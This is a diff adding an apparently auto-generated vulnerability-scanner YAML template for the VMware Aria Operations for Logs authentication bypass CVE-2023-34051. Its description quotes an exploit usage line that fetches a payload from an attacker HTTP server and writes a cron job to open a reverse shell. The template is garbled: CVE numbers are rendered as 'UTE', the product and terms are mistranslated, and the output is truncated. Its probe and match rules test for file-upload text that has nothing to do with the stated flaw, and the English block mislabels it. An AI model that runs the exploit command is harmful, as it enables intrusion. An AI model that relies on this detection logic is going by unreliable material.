@@ -1,0 +1,113 @@
+Id:
+VulnIde: 'vuln-Tss-5833'
+Name: 'VMware Aria Operations for Logs 身份验证绕过漏洞(CVE-2023-34051)'
+CVEId: 'CVE-2023-34051'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/vmware-vrealize-cve-2022-31706-iocs/'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      upload success
+      上传成功
+      save path
+      文件上传成功
+      shell.jpg
+      /scripts/
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-434'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】VMware Aria Operations for Logs 身份验证绕过漏洞(CVE-2023-34051)
+  
+  【复现要点（语料节选）】
+  %3Cp%3E#UTE-2023-34051%3Cbr%3E
+  UTE-2023-34051是一种身份验证旁路，可以绕过VMSA-2023-0001的补丁。%3Cbr%3E
+  VMSA-2023-0001 for Veritas Log Insight包括以下CVS：%3C/p%3E
+  %3Cul%3E
+  %3Cli%3EVMware Log Insight目录泄露漏洞（UTE-2022-31706）%3C/li%3E
+  %3Cli%3EVMware Log Insight破坏的访问控制漏洞（UTE-2022-31704）%3C/li%3E
+  %3Cli%3EVMware Log Insight包含信息泄露漏洞（UTE-2022-31711）%3C/li%3E
+  %3C/ul%3E
+  %3Cp%3E此漏洞的默认配置写入cron作业以创建%3Cbr%3E
+  反向外壳。请务必更改“有效负载”文件以适合您的环境。%3C/p%3E
+  %3Cp%3E##技术分析%3Cbr%3E
+  该漏洞的技术根本原因分析可以在我们的博客上找到：%3Cbr%3E
+  %3Ca href="https://www.horizon3.ai/vmware-aria-operations-for-logs-cve-2023-34051-technical-deep-dive"%3Ehttps://www.horizon3.ai/vmware-aria-operations-for-logs-cve-2023-34051-technical-deep-dive%3C/a%3E%3C/p%3E
+  %3Cp%3E##妥协指标%3Cbr%3E
+  为了分析日志洞察实例的妥协指标，请查看我们的IO博客：%3Cbr%3E
+  %3Ca href="https://www.horizon3.ai/vmware-vrealize-cve-2022-31706-iocs/"%3Ehttps://www.horizon3.ai/vmware-vrealize-cve-2022-31706-iocs/%3C/a%3E%3C/p%3E
+  %3Cp%3E##总结%3Cbr%3E
+  此Pod滥用IP地址欺骗和各种Thrift PRC端点来实现任意文件写入。%3C/p%3E
+  %3Cp%3E##用途%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E$ python3 VMSA-2023-0001.py --target_address 192.168.4.133 --http_server_address 192.168.4.60 --http_server_port 8080 --payload_file payload --payload_path /etc/cron.d/exploit 
+  [+] Usin
+  
+  【判定依据】上传请求返回成功特征即判定（后续需人工确认落盘路径）。
+  【语料来源】xsssql（xsssql/aid-10467）
+Solution: |-
+  上传文件重命名并隔离存储，校验类型/内容白名单，上传目录禁止执行权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=110467
+  https://github.com/horizon3ai/CVE-2023-34051
+  http://{http_server_address}:{http_server_port}/exploit.tar
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: VMware Aria Operations for Logs 身份验证绕过漏洞(CVE-2023-34051)
+    Description: |
+      【语料描述】VMware Aria Operations for Logs 身份验证绕过漏洞(CVE-2023-34051)
+      
+      【复现要点（语料节选）】
+      %3Cp%3E#UTE-2023-34051%3Cbr%3E
+      UTE-2023-34051是一种身份验证旁路，可以绕过VMSA-2023-0001的补丁。%3Cbr%3E
+      VMSA-2023-0001 for Veritas Log Insight包括以下CVS：%3C/p%3E
+      %3Cul%3E
+      %3Cli%3EVMware Log Insight目录泄露漏洞（UTE-2022-31706）%3C/li%3E
+      %3Cli%3EVMware Log Insight破坏的访问控制漏洞（UTE-2022-31704）%3C/li%3E
+      %3Cli%3EVMware Log Insight包含信息泄露漏洞（UTE-2022-31711）%3C/li%3E
+      %3C/ul%3E
+      %3Cp%3E此漏洞的默认配置写入cron作业以创建%3Cbr%3E
+      反向外壳。请务必更改“有效负载”文件以适合您的环境。%3C/p%3E
+      %3Cp%3E##技术分析%3Cbr%3E
+      该漏洞的技术根本原因分析可以在我们的博客上找到：%3Cbr%3E
+      %3Ca href="https://www.horizon3.ai/vmware-aria-operations-for-logs-cve-2023-34051-technical-deep-dive"%3Ehttps://www.horizon3.ai/vmware-aria-operations-for-logs-cve-2023-34051-technical-deep-dive%3C/a%3E%3C/p%3E
+      %3Cp%3E##妥协指标%3Cbr%3E
+      为了分析日志洞察实例的妥协指标，请查看我们的IO博客：%3Cbr%3E
+      %3Ca href="https://www.horizon3.ai/vmware-vrealize-cve-2022-31706-iocs/"%3Ehttps://www.horizon3.ai/vmware-vrealize-cve-2022-31706-iocs/%3C/a%3E%3C/p%3E
+      %3Cp%3E##总结%3Cbr%3E
+      此Pod滥用IP地址欺骗和各种Thrift PRC端点来实现任意文件写入。%3C/p%3E
+      %3Cp%3E##用途%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E$ python3 VMSA-2023-0001.py --target_address 192.168.4.133 --http_server_address 192.168.4.60 --http_server_port 8080 --payload_file payload --payload_path /etc/cron.d/exploit 
+      [+] Usin
+      
+      【判定依据】上传请求返回成功特征即判定（后续需人工确认落盘路径）。
+      【语料来源】xsssql（xsssql/aid-10467）
+    Solution: |
+      上传文件重命名并隔离存储，校验类型/内容白名单，上传目录禁止执行权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Arbitrary File Upload (xsssql aid-10467)
+    Description: |
+      [Corpus] Arbitrary File Upload in the component described by the article (aid-10467). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Rename and isolate uploaded files, validate type/content against an allowlist, and disable execution on upload directories.
+    AffectedProducts: ""
